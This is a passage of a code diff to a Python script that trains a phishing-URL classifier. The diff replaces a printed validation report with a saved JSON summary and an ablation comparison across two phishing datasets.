+    avg_ms = ((time.perf_counter() - t0) / 100.0) * 1000.0
 
-    print("\n" + "=" * 60)
-    print("  DUAL-BRANCH PHISHING DL VALIDATION METRICS")
-    steam_res = clf.predict("p2p-sgp1.discovery.steamserver.net")
-    print(f"  Steam Check: p2p-sgp1.discovery.steamserver.net -> score={steam_res['score_100']}/100 (is_phishing={steam_res['is_phishing']})")
-    print("=" * 60)
-    print(f"  Corpus:      {CORPUS_PATH.name} ({n} samples)")
-    print(f"  Val Split:   {len(y_val)} samples (TP={tp}, FP={fp}, FN={fn}, TN={tn})")
-    print(f"  Accuracy:    {acc * 100:.2f}%")
-    print(f"  Precision:   {prec * 100:.2f}%")
-    print(f"  Recall:      {rec * 100:.2f}%")
-    print(f"  F1-score:    {f1 * 100:.2f}%")
-    print(f"  NumPy Speed: {avg_ms:.2f} ms / inference (target < 5ms)")
-    print(f"  Artifacts:   {WEIGHTS_PATH} + {VOCAB_PATH.name}")
-    steam_res = clf.predict("p2p-sgp1.discovery.steamserver.net")
-    print(f"  Steam Check: p2p-sgp1.discovery.steamserver.net -> score={steam_res['score_100']}/100 (is_phishing={steam_res['is_phishing']})")
-    print("=" * 60)
-
-    return {
-        "n_samples": float(n),
-        "accuracy": round(acc, 4),
-        "precision": round(prec, 4),
-        "recall": round(rec, 4),
-        "f1": round(f1, 4),
-        "avg_ms": round(avg_ms, 3),
+    summary = {
+        "seed": args.seed,
+        "epochs": args.epochs,
+        "vocab_size": len(vocab),
+        "dataset_meta": meta,
+        "with_official_domain": metrics_with,
+        "without_official_domain": metrics_no,
+        "exported_model": "without_official_domain",
+        "exported_weights_sha256": sha256_file(WEIGHTS_PATH),
+        "exported_vocab_sha256": sha256_file(VOCAB_PATH),
+        "numpy_avg_ms_100runs": round(avg_ms, 3),
+        "total_elapsed_sec": round(time.perf_counter() - t_start, 2),
     }
+    SUMMARY_PATH.parent.mkdir(parents=True, exist_ok=True)
+    with open(SUMMARY_PATH, "w", encoding="utf-8") as fh:
+        json.dump(summary, fh, ensure_ascii=False, indent=2)
+
+    print("\n" + "=" * 72)
+    print("  ABLATION COMPARISON (TEST SET — ZERO ROOT-DOMAIN OVERLAP)")
+    print("=" * 72)
+    for name, m in [("WITH is_official_domain", metrics_with), ("WITHOUT is_official_domain", metrics_no)]:
+        ta, tpvn, tphi = m["test_all"], m["test_phishvn"], m["test_phiusiil"]
+        print(f"  [{name}]")
+        print(
+            f"    Test ALL      (n={ta['n']}): Acc={ta['accuracy']*100:.2f}% | Prec={ta['precision']*100:.2f}% "
+            f"| Rec={ta['recall']*100:.2f}% | F1={ta['f1']*100:.2f}% | FPR={ta['fpr']*100:.2f}% "
+            f"(TP={ta['tp']}, FP={ta['fp']}, TN={ta['tn']}, FN={ta['fn']})"
+        )
+        print(
+            f"    Test PhishVN  (n={tpvn['n']}): Acc={tpvn['accuracy']*100:.2f}% | Prec={tpvn['precision']*100:.2f}% "
+            f"| Rec={tpvn['recall']*100:.2f}% | F1={tpvn['f1']*100:.2f}% | FPR={tpvn['fpr']*100:.2f}%"
+        )
+        print(
+            f"    Test PhiUSIIL (n={tphi['n']}): Acc={tphi['accuracy']*100:.2f}% | Prec={tphi['precision']*100:.2f}% "
+            f"| Rec={tphi['recall']*100:.2f}% | F1={tphi['f1']*100:.2f}% | FPR={tphi['fpr']*100:.2f}%"
+        )
+    print(f"\n  Exported: {WEIGHTS_PATH.name} (sha256={summary['exported_weights_sha256'][:16]}...)")
+    print(f"  NumPy Inference Speed: {avg_ms:.3f} ms / URL")
+    print(f"  Saved summary: {SUMMARY_PATH}")
+    print("=" * 72)
 
 
 if __name__ == "__main__":
-    train_and_export()
+    main()
